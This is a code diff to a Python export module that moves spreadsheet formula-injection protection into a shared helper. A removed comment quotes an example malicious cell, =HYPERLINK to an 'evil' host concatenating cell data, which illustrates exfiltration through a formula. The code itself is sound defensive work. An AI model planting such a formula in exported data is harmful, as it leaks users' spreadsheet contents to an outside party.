@@ -29,6 +29,8 @@ from fleetmule_core.services.billing.receipt_service import (
 )
 from fleetmule_core.services.docs.pdf.brand import wordmark_png_data_uri
 
+from src.utils.spreadsheet import neutralize_formula
+
 logger = structlog.get_logger()
 
 ExportFormat = Literal["csv", "xlsx", "pdf"]
@@ -83,21 +85,10 @@ def _money_str(cents: Any, *, symbol: bool) -> str:
     return f"${amount:,.2f}" if symbol else f"{amount:.2f}"
 
 
-# Excel and Sheets read a leading =, +, -, @, tab or CR as the start of a
-# formula, and openpyxl goes further: it binds any multi-character string
-# starting with "=" as a real formula cell rather than text.  Text columns carry
-# user-supplied data (a ledger description embeds a driver/candidate name, a
-# carrier name is free text), so an unescaped cell like
-# ``=HYPERLINK("https://evil/"&A2,"Open")`` would execute on the owner's machine
-# when they open the download — and CSV ships a BOM precisely so Excel opens it.
-# A leading apostrophe is the standard defusal: Excel strips it on display and
-# keeps the value inert.
-_FORMULA_LEADERS = frozenset("=+-@\t\r")
-
-
-def _neutralize(text: str) -> str:
-    """Defuse a cell a spreadsheet would otherwise interpret as a formula."""
-    return f"'{text}" if text[:1] in _FORMULA_LEADERS else text
+# Text columns carry user-supplied data (a ledger description embeds a
+# driver/candidate name, a carrier name is free text), and CSV ships a BOM
+# precisely so Excel opens it; see ``neutralize_formula``.
+_neutralize = neutralize_formula
 
 
 def _cell(column: ExportColumn, value: Any, *, fmt: ExportFormat) -> Any:
